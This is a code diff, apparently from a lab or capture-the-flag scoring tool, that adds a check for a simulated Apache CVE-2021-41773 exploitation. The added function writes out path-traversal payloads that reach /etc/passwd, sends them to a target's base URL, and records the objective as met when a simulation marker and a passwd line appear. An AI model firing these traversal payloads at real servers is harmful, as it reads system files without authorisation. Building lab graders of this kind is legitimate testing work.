@@ -196,6 +196,45 @@ def cve_objective(asset: Dict[str, Any]) -> Optional[Dict[str, Any]]:
     return result
 
 
+def simulated_cve_objectives(asset: Dict[str, Any]) -> List[Dict[str, Any]]:
+    base_url = asset.get("base_url")
+    artifact_urls = asset.get("artifact_urls", [])
+    if not base_url and not artifact_urls:
+        return []
+
+    candidates = list(artifact_urls)
+    if base_url:
+        candidates.extend(
+            [
+                _join_url(base_url, "/vulnerable/cve-2021-41773-proof.txt"),
+                _join_url(base_url, "/vulnerable/.%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd"),
+                _join_url(base_url, "/vulnerable/..%2f..%2f..%2fetc%2fpasswd"),
+            ]
+        )
+
+    results: List[Dict[str, Any]] = []
+    seen = set()
+    for url in candidates[:80]:
+        if url in seen or "/vulnerable/" not in url:
+            continue
+        seen.add(url)
+        fetched = _fetch_text(url)
+        if not fetched["ok"]:
+            continue
+        body = fetched["body"]
+        if "SIMULATED CVE-2021-41773 PROOF" in body and "root:x:0:0" in body:
+            result = _objective_result(
+                asset,
+                "cve_exploited",
+                True,
+                source=url,
+                evidence="simulated_cve_2021_41773_path_traversal_proof",
+            )
+            result["cve"] = "CVE-2021-41773"
+            return [result]
+    return results
+
+
 def ftp_objectives(asset: Dict[str, Any]) -> List[Dict[str, Any]]:
     target = asset.get("ip")
     open_ports = asset.get("open_ports", [])
@@ -579,7 +618,14 @@ def run_objectives(assets: List[Dict[str, Any]]) -> List[Dict[str, Any]]:
             asset = dict(asset)
             asset["credentials"] = [*asset.get("credentials", []), *discovered_credentials]
 
-        for objective in (ssh_post_access_objectives, ftp_objectives, capture_flag_objective, access_objective, cve_objective):
+        for objective in (
+            simulated_cve_objectives,
+            ssh_post_access_objectives,
+            ftp_objectives,
+            capture_flag_objective,
+            access_objective,
+            cve_objective,
+        ):
             result = objective(asset)
             if isinstance(result, list):
                 results.extend(result)
